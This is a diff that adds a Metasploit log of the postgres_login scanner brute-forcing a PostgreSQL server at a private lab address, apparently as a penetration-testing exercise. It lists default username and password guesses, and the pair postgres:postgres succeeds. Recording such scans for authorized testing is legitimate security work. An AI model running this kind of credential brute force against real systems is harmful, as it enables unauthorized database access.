@@ -1,0 +1,49 @@
+Module: auxiliary/scanner/postgres/postgres_login
+Target: 192.168.126.128:5432
+Timestamp: 2025-12-01T14:48:50.240148
+
+=== MODULE OUTPUT ===
+                          ########                  #
+                 ##        ###        ####   ##
+                                      ###   ###
+                                    ####   ###
+                     #   #   ###  #   #   ##
+                      ##     ##   ##     ##
+                            https://metasploit.com
+
++ -- --=[ 432 post - 49 encoders - 13 nops - 9 evasion          ]
+
+RHOSTS => 192.168.126.128
+RHOST => 192.168.126.128
+RPORT => 5432
+[!] Unknown datastore option: LHOST. Did you mean RHOST?
+LHOST => 172.17.245.152
+[!] Unknown datastore option: LPORT. Did you mean RPORT?
+LPORT => 4444
+USERNAME => postgres
+PASSWORD => postgres
+[+] 192.168.126.128:5432  - 192.168.126.128:5432 - Login Successful: postgres:postgres@template1
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :tiger@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :password@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: :admin@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:tiger@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:password@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: scott:admin@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:tiger@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:postgres@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:admin@template1 (Incorrect: Invalid username or password)
+[-] 192.168.126.128:5432  - 192.168.126.128:5432 - LOGIN FAILED: admin:password@template1 (Incorrect: Invalid username or password)
+[*] 192.168.126.128:5432  - Scanned 1 of 1 hosts (100% complete)
+[*] 192.168.126.128:5432  - Bruteforce completed, 1 credential was successful.
+[*] 192.168.126.128:5432  - You can open a Postgres session with these credentials and CreateSession set to true
+[*] Auxiliary module execution completed
